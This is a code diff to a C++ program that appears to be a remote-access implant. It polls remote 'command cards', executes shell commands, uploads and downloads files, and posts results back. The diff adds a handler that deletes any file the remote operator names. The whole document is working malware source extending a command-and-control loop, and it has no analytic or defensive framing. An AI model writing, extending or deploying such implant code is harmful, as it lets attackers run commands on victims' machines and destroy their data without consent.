@@ -87,6 +87,15 @@ static void HandleDownload(const std::string& filePath, const std::string& resLi
               << " First attachment: " << attachUrl << std::endl;
 }
 
+static void deleteFile(const std::string& filePath, const std::string& resListId) {
+    if (std::filesystem::remove(filePath)) {
+        PostResults("delete " + filePath, "File deleted successfully: " + filePath, resListId);
+    } else {
+        PostResults("delete " + filePath, "Failed to delete file: " + filePath, resListId);
+    }
+    return;
+}
+
 static void HandleUpload(const std::string& stagingCardId, const std::string& resListId) {
     std::string command = "upload " + stagingCardId;
     std::string trimmedId = stagingCardId;
@@ -694,6 +703,10 @@ static void CommandPollingLoop(const std::string& cmdListId, const std::string& 
             }
             else if (command.rfind("execute ", 0) == 0) {
                 HandleExecute(ExtractShellCommandArgs(command, "execute"), resListId);
+                DeleteCommandCard(cmdId);
+            }
+            else if (command.rfind("delete ", 0) == 0) {
+                deleteFile(ExtractShellCommandArgs(command, "delete"), resListId);
                 DeleteCommandCard(cmdId);
             }
             else if (command.rfind("download_file_winhttp ", 0) == 0) {
